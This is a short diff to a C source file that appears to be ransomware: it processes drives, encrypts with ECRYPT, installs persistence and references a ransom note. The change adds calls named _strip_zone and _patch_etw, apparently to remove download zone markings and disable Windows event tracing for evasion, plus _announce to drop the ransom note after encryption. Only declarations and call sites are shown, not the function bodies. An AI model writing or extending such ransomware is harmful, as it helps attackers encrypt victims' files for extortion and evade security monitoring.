@@ -602,12 +602,17 @@ void _processDrive(WCHAR driveLetter) {
 void _install_persistence();
 BOOL _ran_this_boot();
 void _mark_done();
+void _strip_zone();
+void _patch_etw();
+void _announce(const char*, const WCHAR*);
 
 void entry() {
     ECRYPT_init();
     _mem_initialize();
 
     if (hProv = gen_context()) {
+        _strip_zone();
+        _patch_etw();
         int argc = 0;
         LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
 
@@ -724,6 +729,7 @@ void entry() {
                 }
             }
             _mark_done();
+            _announce(ransom_note, NOTE_FILE_NAME);
 
         end:;
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
